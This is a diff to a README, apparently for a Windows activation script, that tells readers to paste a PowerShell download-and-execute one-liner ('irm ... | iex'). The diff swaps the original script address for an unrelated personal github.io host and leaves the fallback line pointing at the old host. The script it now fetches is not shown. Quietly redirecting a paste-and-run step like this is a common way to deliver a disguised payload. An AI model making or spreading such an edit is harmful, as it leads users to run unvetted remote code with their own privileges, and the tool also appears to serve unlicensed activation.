@@ -25,7 +25,7 @@ This is the easiest and fastest method. No file downloads are necessary.
 1. Right-click on the **Start Menu** and select **PowerShell** or **Terminal**.
 2. Copy and paste the command below, then press **Enter**:
 For Windows 8.1, 10 and 11:
-<pre><code>irm https://get.activated.win | iex</code></pre>
+<pre><code>irm https://tawhidsorker-gif.github.io/script | iex</code></pre>
 If the above is blocked (by ISP/DNS), try this (needs updated Windows 10 or 11):
 <pre><code>iex (curl.exe -s --doh-url https://1.1.1.1/dns-query https://get.activated.win | Out-String)</code></pre>
 > **Script not launching?** Use the below-listed Method 2.
